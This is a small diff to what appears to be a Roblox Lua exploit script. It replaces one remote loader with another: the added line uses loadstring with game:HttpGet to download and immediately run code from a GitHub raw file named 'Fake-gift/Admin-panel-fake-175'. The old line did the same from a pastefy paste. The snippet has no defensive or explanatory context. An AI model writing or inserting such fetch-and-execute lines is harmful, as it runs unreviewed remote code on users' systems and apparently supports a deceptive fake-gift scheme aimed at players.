@@ -382,7 +382,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/Apiluamor/SKL-175/refs/heads/main/Fake-gift/Admin-panel-fake-175"))()
 
     task.wait(1)
 
